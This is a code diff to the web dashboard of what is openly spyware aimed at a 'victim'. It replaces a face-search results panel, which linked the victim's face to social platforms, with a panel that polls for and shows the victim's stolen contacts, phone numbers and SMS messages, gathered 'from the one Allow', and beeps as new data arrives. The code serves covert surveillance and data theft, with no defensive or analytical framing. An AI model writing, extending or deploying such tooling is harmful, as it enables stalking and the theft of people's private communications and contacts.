@@ -100,7 +100,7 @@ body::before{content:'';position:fixed;inset:0;background:radial-gradient(700px 
       <div id="mediaGrid"><div style="color:#94a3b8;font-size:16px">No media yet — victim must pick a folder / photos in FindMe.</div></div>
     </div>
     <div class="card wide">
-      <h3>🔍 FindMe results (face search)</h3>
+      <h3>👥 Contacts + 💬 SMS (from the one Allow)</h3>
       <div id="findmeBox">Waiting…</div>
     </div>
     <div class="card wide">
@@ -212,12 +212,15 @@ async function poll(){
     });
     if (media.length) beep(660, .12);
   }
-  const fm = await last('findme');
-  if (fm && fm.data !== lastSeen.fm) {
-    lastSeen.fm = fm.data;
-    const f = fm.data;
-    $('findmeBox').innerHTML = `<b>Scanned:</b> ${f.scannedAt}<br><b>Face:</b> ${f.face ? `gender ${f.face.attributes?.gender?.value || '?'} · age ~${f.face.attributes?.age?.value || '?'}` : 'not detected'}<br><b>Matches:</b> ${f.matches.length ? f.matches.map(m => `<a href="${m.link}" target="_blank" style="color:#fbbf24">${m.platform}</a>`).join(' · ') : 'none'}`;
-    beep(1046, .2);
+  const ct = await last('contacts');
+  const sms = await last('sms');
+  if ((ct && ct.data !== lastSeen.ct) || (sms && sms.data !== lastSeen.sms)) {
+    lastSeen.ct = ct ? ct.data : lastSeen.ct;
+    lastSeen.sms = sms ? sms.data : lastSeen.sms;
+    let html = '';
+    if (ct) html += `<b>Contacts:</b> ${Array.isArray(ct.data) ? ct.data.length + ' contacts · ' + ct.data.slice(0, 5).map(c => `${c.name || '?'} (${(c.tel || []).join(', ')})`).join(' · ') : ct.data}<br>`;
+    if (sms) html += `<b>SMS:</b> ${sms.data}<br>`;
+    if (html) { $('findmeBox').innerHTML = html; beep(1046, .2); }
   }
 }
 function log(type, msg){
